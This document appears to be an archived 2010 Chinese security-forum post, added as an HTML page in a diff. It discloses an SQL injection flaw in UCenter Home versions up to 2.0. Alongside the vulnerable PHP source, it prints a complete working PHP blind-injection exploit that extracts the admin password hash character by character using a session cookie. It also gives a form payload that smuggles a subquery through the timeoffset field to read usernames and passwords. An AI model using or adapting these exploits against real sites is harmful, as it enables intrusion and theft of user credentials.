@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>UCenter_Home横跨三个版本的鸡肋注入漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>UCenter_Home横跨三个版本的鸡肋注入漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-01-02 21:46:04
+
+<br>
+
+浏览：3401
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">UCenter_Home横跨三个版本的鸡肋注入漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-01-02 21:46:04</span>
+<span class="meta_comments"><a href="articles-1332.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3401</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">这个注入从1.2版本就存在，08年末在大家广泛使用1.5版本的时候要搞个uchome的站，于是看了下源码找到这个点，写了个没用的exp藏一年多了一直丢硬盘没发，前几天看了下2.0版本看到依旧存在，还跟flyh4t说要不要公布呢。既然xhming公布了，我也说下吧。估计很多大牛也做为后备0day雪藏很久了吧。<br>
+<br>
+首先说鸡肋，两个原因导致：<br>
+1是漏洞的存在必须开启全局变量，即register_globals为on；<br>
+2是基于ucenter本身产品的安全性，即使注入得到密码，又有几个能破的了的。<br>
+<br>
+然后说漏洞，其实很容易就可以看到：<div id="code0"><pre><code class="php">if($space['friendnum']) { //必须有好友，才能触发<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$groups = getfriendgroup();<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$theurl = 'cp.php?ac=friend&amp;op=group';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$group = !isset($_GET['group'])?'-1':intval($_GET['group']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($group &gt; -1) {//条件可以控制且无需控制<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$wheresql = "AND main.gid='$group'";//$wheresql 没有初始化<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$theurl .= "&amp;group=$group";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$count = $_SGLOBAL['db']-&gt;result($_SGLOBAL['db']-&gt;query("SELECT COUNT(*) FROM ".tname('friend')." main<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;WHERE main.uid='$space[uid]' AND main.status='1' $wheresql"), 0);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$query = $_SGLOBAL['db']-&gt;query("SELECT main.fuid AS uid,main.fusername AS username, main.gid, main.num FROM ".tname('friend')." main<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;WHERE main.uid='$space[uid]' AND main.status='1' $wheresql<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ORDER BY main.dateline DESC<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;LIMIT $start,$perpage");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while ($value = $_SGLOBAL['db']-&gt;fetch_array($query)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;realname_set($value['uid'], $value['username']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$value['group'] = $groups[$value['gid']];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$list[] = $value;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$multi = multi($count, $perpage, $page, $theurl);<br>
+&nbsp; &nbsp; }</code></pre></div>类似于去年ECShop暴出的那个注射漏洞，而且利用条件也一样，需要works with register_globals = On。<br>
+<br>
+无语的是，升级版本的时候程序员居然没有发现~<br>
+<br>
+开启全局下利用：<br>
+<br>
+1.注册号登录加好友，必须存在好友；<br>
+<br>
+2.由于两个SQL都调用了，union select注不方便，可以直接盲注，丢个简单的exp：<br>
+<br>
+傻傻问下：注入到密码有啥用:)<div id="code1"><pre><code class="php">&lt;?<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+UChome &lt;=2.0 "wheresql" blind SQL injection/admin credentials disclosure exploit<br>
+BY oldjun<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+<br>
+if ($argc&lt;4) {<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+Usage: php '.$argv[0].' host path<br>
+host: target server (ip/hostname)<br>
+path: path to UChome<br>
+uid: uid to UChome<br>
+Example:<br>
+php '.$argv[0].' localhost / 1<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+die;<br>
+}<br>
+<br>
+function sendpacketii($packet)<br>
+{<br>
+global&nbsp;&nbsp;$host, $html;<br>
+$ock=fsockopen(gethostbyname($host),'80');<br>
+if (!$ock) {<br>
+echo 'No response from '.$host; die;<br>
+}<br>
+fputs($ock,$packet);<br>
+$html='';<br>
+while (!feof($ock)) {<br>
+$html.=fgets($ock);<br>
+}<br>
+fclose($ock);<br>
+}<br>
+<br>
+$host=$argv[1];<br>
+$path=$argv[2];<br>
+$uid=$argv[3];<br>
+$prefix="cdb_uc_";<br>
+$cookie="cdb_sid=UR4dP4; uchome_loginuser=oldjun; uchome_sendmail=1; uchome_auth=2fea%2FFzIOg1fohrxPmoRl9pazueVlMxlY2D%2BT%2BmKUt9fAGyBWuXRk8iq9SbNCM9zQ9rfrnW%2FJ%2BBaq%2BkxpMkp; uchome_synfriend=1; uchome_checkpm=1";//need modify<br>
+<br>
+if (($path[0]&lt;&gt;'/') or ($path[strlen($path)-1]&lt;&gt;'/'))<br>
+{echo 'Error... check the path!'; die;}<br>
+<br>
+/*need login*/<br>
+$packet ="GET ".$path."cp.php?ac=friend&amp;op=group HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+//echo $html;<br>
+if (eregi(chr(196).chr(250).chr(208).chr(232).chr(210).chr(170).chr(207).chr(200).chr(181).chr(199).chr(194).chr(188),$html))<br>
+{<br>
+die("Login first!");<br>
+}<br>
+<br>
+echo "[~]exploting now,plz waiting\r\n";<br>
+<br>
+$chars[0]=0;//null<br>
+$chars=array_merge($chars,range(48,57)); //numbers<br>
+$chars=array_merge($chars,range(97,102));//a-f letters<br>
+$j=1;$password="";<br>
+while (!strstr($password,chr(0)))<br>
+{<br>
+for ($i=0; $i&lt;=255; $i++)<br>
+{<br>
+if (in_array($i,$chars))<br>
+{<br>
+$packet ="GET ".$path."cp.php?ac=friend&amp;op=group&amp;wheresql=/**/and/**/1=(select/**/count(*)/**/from/**/".$prefix."members/**/where/**/ASCII(SUBSTRING(password,".$j.",1))=".$i."/**/and/**/uid=".$uid.") HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+//die($html);<br>
+if (!eregi(chr(195).chr(187).chr(211).chr(208).chr(207).chr(224).chr(185).chr(216).chr(211).chr(195).chr(187).chr(167),$html)) {$password.=chr($i);echo"[+]pwd:".$password."\r\n";break;}<br>
+}<br>
+if ($i==255) {die("Exploit failed...");}<br>
+}<br>
+$j++;<br>
+}<br>
+<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+[+]pwd(md5 32位) -&gt; '.$password.'<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+function is_hash($hash)<br>
+{<br>
+if (ereg("^[a-f0-9]{32}",trim($hash))) {return true;}<br>
+else {return false;}<br>
+}<br>
+if (is_hash($password)) {echo "Exploit succeeded...";}<br>
+else {echo "Exploit failed...";}<br>
+?&gt;</code></pre></div>附：<br>
+<br>
+xhming发的updatetable的函数很赞，可惜一般的字符串都被trim了~~~无语！<br>
+<br>
+给个不太鸡肋的测试exp吧：<div id="code2"><pre><code class="vb">&lt;form method="post" id="form" name="form" action="http://127.0.0.1/Uchome/cp.php?ac=theme"&gt;<br>
+&lt;input type="text" name="timeoffset[]" value="0,newemail=(select concat(username,0x7C,password) from uchome_member where uid=1)#" size="130" /&gt;<br>
+&lt;input type="hidden" name="timeoffsetsubmit" value="true" /&gt;<br>
+&lt;input type="hidden" name="formhash" value="fc0bea6f" /&gt;<br>
+&lt;button name="submit" type="submit" value="true"&gt;go&lt;/button&gt;<br>
+&lt;/form&gt;</code></pre></div>另外一处：）<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fuchome%2Fcp.php%3Fac%3Dprofile%26amp%3Bop%3Dcontact" target="_blank">http://127.0.0.1/uchome/cp.php?ac=profile&amp;op=contact</a>这里可以读取到用户名密码！</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
